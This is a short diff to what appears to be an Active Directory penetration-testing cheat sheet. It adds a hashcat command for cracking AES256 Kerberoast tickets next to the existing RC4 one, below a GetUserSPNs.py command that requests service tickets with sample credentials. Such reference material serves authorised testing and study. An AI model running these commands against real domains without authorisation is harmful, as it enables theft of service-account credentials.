@@ -23,7 +23,8 @@ references:
 ```bash
 # Request service tickets, crack them offline (weak service-account passwords)
 GetUserSPNs.py -request -dc-ip TARGET DOMAIN/jsmith:'Winter2026!'
-hashcat -m 13100 kerberoast.hash /usr/share/wordlists/rockyou.txt
+hashcat -m 13100 kerberoast.hash /usr/share/wordlists/rockyou.txt   # RC4, $krb5tgs$23$
+hashcat -m 19700 kerberoast.hash /usr/share/wordlists/rockyou.txt   # AES256, $krb5tgs$18$
 ```
 
 ## AS-REP roasting (no pre-auth)
